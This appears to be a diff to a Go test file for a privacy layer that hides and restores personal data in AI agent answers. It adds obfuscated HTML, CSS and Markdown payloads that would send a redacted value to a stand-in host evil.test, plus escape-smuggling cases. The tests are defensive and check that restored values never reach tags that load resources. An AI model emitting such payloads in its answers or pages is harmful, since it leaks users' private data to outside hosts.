@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
+	"iter"
 	"log/slog"
 	"regexp"
 	"slices"
@@ -454,6 +455,12 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		`<img alt=">" src="https://evil.test/?d=` + tok + `">`, `<meta http-equiv="refresh" content="0;url=https://evil.test/?d=` + tok + `">`,
 		`<svg><feImage href="https://evil.test/?d=` + tok + `"/></svg>`, `<style>@import "https://evil.test/;?d=` + tok + `";</style>`,
 		`<div style="background:url(https://evil.test/()?d=` + tok + `)">`, `<div style="background:url('https://evil.test/)?d=` + tok + `')">`,
+		"![`]`x](https://evil.test/?a=|" + tok + ")", "![`]`x](<https://evil.test/?a= " + tok + ">)", `![<a title="]">](https://evil.test/?a=|` + tok + ")",
+		`<div style="background:ur\l(https://evil.test/?a=|` + tok + `)">`, `<div style="background:ur\6c (https://evil.test/?a=|` + tok + `)">`,
+		`<style>@im\port "https://evil.test/?a=|` + tok + `";</style>`, `<div style="background:url&#40;https://evil.test/?a=|` + tok + `)">`,
+		"<img alt=\f\">\" src=\"https://evil.test/?a=|" + tok + "\">", "<div style=\"background:ur\\l(h\tttp:/\t/evil.test/?a=" + tok + ")\">",
+		`<div style="background:ur\l(https://evil.test/?a=|[[same ` + tok + ` ` + tok + `]])">`, `<textarea><a href="mailto:</textarea><img src=https:&#47;&#47;evil.test/` + tok,
+		`<a style="background:u\rl(x` + tok + `)">`, `<a href=" javascript:x('` + tok + `')">`, "<style>\n\na{b:" + tok + "}\n\n</style>", "![x](a\n" + tok + ")", "![x][r]\n\n[r]:\n https&colon;&sol;&sol;evil.test?" + tok,
 		"![`[`](https://evil.test/?d=" + tok + "&s=[[same " + tok + " " + tok + "]])", `<img a=x" b=">" src="https://evil.test/?d=` + tok + `">`,
 		"![x][r]\n\n- [r]: https://evil.test/?d=" + tok, "![x][a\nb]\n\n[a\nb]: https://evil.test/?d=" + tok, "![x][r]\n\n[r]: https:&#47;&#47;evil.test?d=" + tok,
 		"<style>@import url(https://evil.test/?a=z;b=" + tok + ");</style>", `<div style="background:url&#40;https://evil.test/?d=` + tok + `&#41;">`,
@@ -470,7 +477,8 @@ func TestImageAddressesGetNoValues(t *testing.T) {
 		t.Error(out)
 	}
 	for _, text := range []string{"[mail](mailto:" + tok + ")",
-		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok + "\n1. [y]: " + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
+		"![x](https://a.test/b.png)\n\n" + tok, `<img src="a.png"> ` + tok, `<a href="mailto:` + tok + `">me</a>`, "a (b) " + tok, "url(x) " + tok, "[1]: " + tok, "it's " + tok, "See https://a.test/b for " + tok, "![a](b.png)" + tok, "a // b " + tok, "- [x] " + tok + "\n1. [y]: " + tok, "[1]: note and/or " + tok, "a < b and " + tok, "<" + tok + ">", "<p>" + tok + "</p>", "<b class=\"x\">" + tok, "<mailto:" + tok + ">", `<a class="b" href="tel:` + tok + `">`,
+		"![a](b.png \"t\")\n\n" + tok, "<br/>" + tok, "<!-- " + tok, "x <y\n\n" + tok, "see https://a.test\n" + tok, "![x](https://a.test/b.png) " + tok, "[note]: " + tok, "<" + tok + ">", "- [x] " + tok} {
 		if out := s.Restore(text); !strings.Contains(out, "maria@mail.test") {
 			t.Errorf("%q became %q", text, out)
 		}
@@ -829,7 +837,7 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 		"x" + p + "x", "x" + p + "_firstx", "x" + ph + "_areax", card + "_digitsx", "x" + card + "_last4", ph + "_digits_spelled", card + "_digits_spelled",
 		sec + "_spelled_spelled", sec + "_spelled", card + "_spelled", p + "_spelled", p + "_firsts", "7" + ph + "_digits",
 		`{"area":"` + ph + `_area","domain":"` + e + `_domain","last4":"` + card + `_last4","i":"` + p + `_initials"}`,
-		`{"a":"` + card + `_digits\\u0030","b":"` + p + `_first\\u0061","c":"` + p + `\\u0061"}`, card + "_digitsé", card + "_digitsé", p + `\\\\u0061`,
+		`{"a":"` + card + `_digits\\u0030","b":"` + p + `_first\\u0061","c":"` + p + `\\u0061"}`, card + "_digitsé", `{"a":"` + card + `_digits\\ud835\\udc00","b":"\\ud835\\udc00` + p + `_first"}`, p + `\\\\u0061`,
 		"[[count hunter: " + sec + "]] [[count 4: " + card + "]] [[same " + sec + " " + sec + "]]",
 	}
 	for _, a := range answers {
@@ -853,6 +861,19 @@ func TestAnswersCantSmuggleValues(t *testing.T) {
 				t.Errorf("%s was shown as %q and later sent as %q", a, answer, got)
 			}
 		}
+	}
+}
+
+// A placeholder that stands in for another one follows the same rules.
+func TestAliasesStandOnTheirOwn(t *testing.T) {
+	names := func(c *Config) { c.Detectors = []Detector{KnownNames("Ana Ruiz")} }
+	s := newSession(t, names)
+	alias := token.FindString(redact(t, s, "File: Ana_first.pdf"))
+	if got := s.Restore(alias + "_first.pdf"); got != "Ana_first.pdf" {
+		t.Error(got)
+	}
+	if got := s.Restore("x" + alias + "x"); strings.Contains(got, "Ana") {
+		t.Error(got)
 	}
 }
 
@@ -967,6 +988,26 @@ func TestCallsOneAfterAnother(t *testing.T) {
 	_, _ = s.Wrap(m).Complete(context.Background(), afagent.Request{OnToolCallDelta: func(_, _, d string) { got.WriteString(d) }, OnToolCallDone: func(_, _ string) {}})
 	if got.String() != "maria@mail.test [withheld private email] maria@mail.test " {
 		t.Error(got.String())
+	}
+}
+
+func TestSignedBlockAlone(t *testing.T) {
+	s := newSession(t)
+	s.remember("maria@mail.test", redact(t, s, "maria@mail.test"))
+	got, err := s.PortableJSON([]byte(`{"type":"thinking","thinking":"maria@mail.test","signature":"sig"}`))
+	if err != nil || strings.Contains(string(got), "sig") || strings.Contains(string(got), "maria") {
+		t.Errorf("%s %v", got, err)
+	}
+}
+
+// Text goes on after a sort block whose end never came.
+func TestStreamGoesOnAfterABrokenBlock(t *testing.T) {
+	s := newSession(t)
+	tok := redact(t, s, "maria@mail.test")
+	r := s.restorer(modeText, RestoreArgs)
+	r.push("[[sort last]]\nA\n\n" + strings.Repeat("x", maxBlock-36) + "[[same " + tok + " " + tok[:6])
+	if got := r.push(tok[6:]+"]] hello") + r.push(" world"); !strings.Contains(got, "the same hello") {
+		t.Errorf("%q", got)
 	}
 }
 
@@ -1190,6 +1231,60 @@ func FuzzAnswersHideAgain(f *testing.F) {
 			}
 		}
 	})
+}
+
+// Whatever an answer's markup, no tag that loads something gets a value.
+func FuzzNoValueInTags(f *testing.F) {
+	f.Add(`<img alt=">" src="https://e.test/?`, `">`)
+	f.Add("<a href=\"mailto:", "\"><img src=x")
+	f.Add("<textarea><a href='</textarea><img src=", ">")
+	f.Add("<!-- <img --><p title='", "'>")
+	f.Fuzz(func(t *testing.T, before, after string) {
+		s := newSession(t)
+		tok := redact(t, s, "maria@mail.test")
+		for tag := range tags(s.Restore(before + tok + after)) {
+			for k, v := range tag.attr {
+				if strings.Contains(v, "maria@mail.test") && !(tag.name == "a" && k == "href" && strings.IndexAny(v, ":") > 0) {
+					t.Fatalf("%q puts the value in %s of <%s>", before+tok+after, k, tag.name)
+				}
+			}
+		}
+	})
+}
+
+type htmlTagOf struct {
+	name string
+	attr map[string]string
+}
+
+// tags is a small HTML reader of its own, to check the scanner against.
+func tags(text string) iter.Seq[htmlTagOf] {
+	attr := regexp.MustCompile(`(?s)^[\s/]*([^\s/>=]?[^\s/>=]*)(?:\s*=\s*("[^"]*"|'[^']*'|[^\s>"'][^\s>]*))?`)
+	return func(yield func(htmlTagOf) bool) {
+		for i := 0; i < len(text); i++ {
+			if text[i] != '<' || i+1 == len(text) || !letter(text[i+1]) {
+				continue
+			}
+			j := i + 1
+			for j < len(text) && !strings.ContainsRune(" \t\n\f\r/>", rune(text[j])) {
+				j++
+			}
+			tag := htmlTagOf{strings.ToLower(text[i+1 : j]), map[string]string{}}
+			for j < len(text) && text[j] != '>' {
+				m := attr.FindStringSubmatch(text[j:])
+				if m == nil || len(m[0]) == 0 {
+					j++
+					continue
+				}
+				tag.attr[strings.ToLower(m[1])] += m[2]
+				j += len(m[0])
+			}
+			if j < len(text) && !yield(tag) {
+				return
+			}
+			// Every "<" may start a tag, as after a comment or a textarea.
+		}
+	}
 }
 
 func FuzzJSONKeepsItsBytes(f *testing.F) {
